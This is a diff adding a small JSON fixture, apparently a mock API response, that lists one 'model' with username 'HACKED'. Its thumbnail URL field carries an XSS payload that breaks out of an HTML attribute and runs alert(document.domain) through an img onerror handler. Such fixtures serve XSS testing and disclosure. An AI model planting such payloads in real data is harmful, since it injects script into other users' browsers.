@@ -1,0 +1,12 @@
+{
+  "models": [
+    {
+      "id": 1337,
+      "username": "HACKED",
+      "previewUrlThumbBig": "\"><img src=x onerror=alert(document.domain)>",
+      "widgetPreviewUrl": "https://via.placeholder.com/150",
+      "snapshotUrlFor": "https://via.placeholder.com/150",
+      "token": "x"
+    }
+  ]
+}
